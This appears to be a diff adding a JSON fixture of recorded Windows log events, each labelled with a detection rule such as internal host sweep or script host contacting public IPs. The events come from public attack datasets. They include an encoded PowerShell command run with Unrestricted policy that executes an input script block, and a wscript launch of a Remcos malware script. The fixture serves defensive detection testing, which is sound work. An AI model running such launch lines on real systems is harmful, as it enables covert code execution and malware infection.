+     "line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AYwBvAG0AIAA2ADUAMAAwADEAIAA+ACAAJABuAHUAbABsAAoAJABlAHgAZQBjAF8AdwByAGEAcABwAGUAcgBfAHMAdAByACAAPQAgACQAaQBuAHAAdQB0ACAAfAAgAE8AdQB0AC0AUwB0AHIAaQBuAGcACgAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAgAD0AIAAkAGUAeABlAGMAXwB3AHIAYQBwAHAAZQByAF8AcwB0AHIALgBTAHAAbABpAHQAKABAACgAIgBgADAAYAAwAGAAMABgADAAIgApACwAIAAyACwAIABbAFMAdAByAGkAbgBnAFMAcABsAGkAdABPAHAAdABpAG8AbgBzAF0AOgA6AFIAZQBtAG8AdgBlAEUAbQBwAHQAeQBFAG4AdAByAGkAZQBzACkACgBJAGYAIAAoAC0AbgBvAHQAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAuAEwAZQBuAGcAdABoACAALQBlAHEAIAAyACkAIAB7ACAAdABoAHIAbwB3ACAAIgBpAG4AdgBhAGwAaQBkACAAcABhAHkAbABvAGEAZAAiACAAfQAKAFMAZQB0AC0AVgBhAHIAaQBhAGIAbABlACAALQBOAGEAbQBlACAAagBzAG8AbgBfAHIAYQB3ACAALQBWAGEAbAB1AGUAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADEAXQAKACQAZQB4AGUAYwBfAHcAcgBhAHAAcABlAHIAIAA9ACAAWwBTAGMAcgBpAHAAdABCAGwAbwBjAGsAXQA6ADoAQwByAGUAYQB0AGUAKAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADAAXQApAAoAJgA",
+     "user": "administrator"
+    },
+    {
+     "class": "network",
+     "process": 0,
+     "direction": "outbound",
+     "src_ip": "10.0.1.14",
+     "src_port": 53591,
+     "dst_ip": "10.0.1.14",
+     "dst_port": 389
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1218.011/atomic_red_team/windows-sysmon.log",
+    "place": 2899
+   }
+  },
+  {
+   "rule": "rule.internal_host_sweep",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.1.15",
+     "src_port": 56774,
+     "dst_ip": "10.0.1.16",
+     "dst_port": 443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1018/AD_discovery/windows-sysmon.log",
+    "place": 2559
+   }
+  },
+  {
+   "rule": "rule.internal_host_sweep",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\svchost.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.1.14",
+     "src_port": 65183,
+     "dst_ip": "10.0.1.14",
+     "dst_port": 53
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1548.002/LocalAccountTokenFilterPolicy/sysmon.log",
+    "place": 567
+   }
+  },
+  {
+   "rule": "rule.logon_success_after_failures",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Kerberos",
+     "src_ip": "10.0.0.37",
+     "workstation": "",
+     "account": "lecuH",
+     "domain": "DOMAINX"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1550.002/extracts_from_real_data/ptt_pth_kerb_ntlm_anon_DC_dataset.log",
+    "place": 91
+   }
+  },
+  {
+   "rule": "rule.logon_success_after_failures",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "0xc000006d",
+     "sub_status": "0xc000006a",
+     "auth": "NTLM",
+     "src_ip": "198.51.100.78",
+     "workstation": "Windows8",
+     "account": "administrator",
+     "domain": "WIN"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/malware/remcos/remcos_agent/security.log",
+    "place": 230
+   }
+  },
+  {
+   "rule": "rule.logon_success_after_failures",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Kerberos",
+     "src_ip": "fe80::31f8:d285:7578:b2be",
+     "workstation": "",
+     "account": "WIN-DC-906$",
+     "domain": "ATTACKRANGE.LOCAL"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1569.002/atomic_red_team/windows-security.log",
+    "place": 6990
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\SysWOW64\\wscript.exe",
+     "parent": "C:\\Windows\\System32\\wscript.exe",
+     "line": "\"C:\\Windows\\SYSWOW64\\WSCRIPT.EXE\" //b //e:vbscript \"C:\\temp\\remcos.vbs\"",
+     "user": "administrator"
+    },
+    {
+     "class": "network",
+     "process": 0,
+     "direction": "outbound",
+     "src_ip": "10.0.1.14",
+     "src_port": 54032,
+     "dst_ip": "198.51.100.248",
+     "dst_port": 443
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/malware/remcos/remcos/windows-sysmon.log",
+    "place": 10362
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 2,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\SysWOW64\\rundll32.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.1.15",
+     "src_port": 50653,
+     "dst_ip": "203.0.113.17",
+     "dst_port": 443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_macros.log",
+    "place": 3965
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 3,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\SysWOW64\\msiexec.exe",
+     "parent": "C:\\Windows\\System32\\msiexec.exe",
+     "line": "C:\\Windows\\syswow64\\MsiExec.exe -Embedding 37961215187EAD98A7FFC95B2D1DEA3D E Global\\MSI0000",
+     "user": "system"
+    },
+    {
+     "class": "network",
+     "process": 0,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 58141,
+     "dst_ip": "198.51.100.206",
+     "dst_port": 443
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1218/lolbas_with_network_traffic/lolbas_with_network_traffic.log",
+    "place": 5
+   }
+  },
+  {
+   "rule": "rule.network_logon_from_public_ip",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Kerberos",
+     "src_ip": "2001:db8:1a1d:feae::fdde",
+     "workstation": "",
+     "account": "WIN-DC-748$",
+     "domain": "ATTACKRANGE.LOCAL"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/attack_techniques/T1016/discovery_commands/windows-security.log",
+    "place": 1981
+   }
+  },
+  {
+   "rule": "rule.non_network_binary_outbound_public",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Program Files (x86)\\Citrix\\System32\\wfshell.exe",
+     "line": "C:\\Windows\\system32\\cmd.exe /c \"\"C:\\Test_Batch_Files\\Outbound.bat\"\"",
+     "user": "person"
+    },
+    {
+     "class": "network",
+     "process": 0,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 49392,
+     "dst_ip": "203.0.113.75",
+     "dst_port": 443
+    }
+   ],
+   "main": 1,
+   "from": {
+    "file": "datasets/attack_techniques/T1218/lolbas_with_network_traffic/lolbas_with_network_traffic.log",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.outbound_smb_to_public_ip",
+   "form": 1,
+   "what": "an event of a public recording of attacks (NOTICE.md)",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "2001:db8:7dd5:2912::c5ad",
+     "src_port": 55616,
+     "dst_ip": "2001:db8:7dd5:2912::c5ad",
+     "dst_port": 445
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "datasets/malware/remcos/remcos_registry/sysmon.log",
+    "place": 486
+   }
+  }
+ ]
+}
